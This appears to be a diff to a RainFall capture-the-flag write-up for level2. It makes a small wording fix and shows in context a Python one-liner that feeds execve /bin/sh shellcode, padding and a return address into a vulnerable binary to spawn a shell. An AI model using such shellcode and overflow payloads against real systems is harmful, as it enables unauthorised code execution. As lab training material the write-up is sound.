@@ -127,7 +127,7 @@ Stack level 0, frame at 0xbffff730:
 ```
 At this point in time, it might be easier to use someone else shellcode. So, referring to shell codes database for study cases, choose a simple one [811](http://shell-storm.org/shellcode/files/shellcode-811.php).
 
-Exploit and log to next level.
+Exploit and log on to the next level.
 ```shell
 level2@RainFall:~$ (python -c "print '\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd\x80' + 'aaaabbbbccccddddeeeeffffgggghhhhiiiijjjjkkkkllllmmmm' + '\x08\xa0\x04\x08'"; cat -)  | ./level2
 1�Ph//shh/bin����°
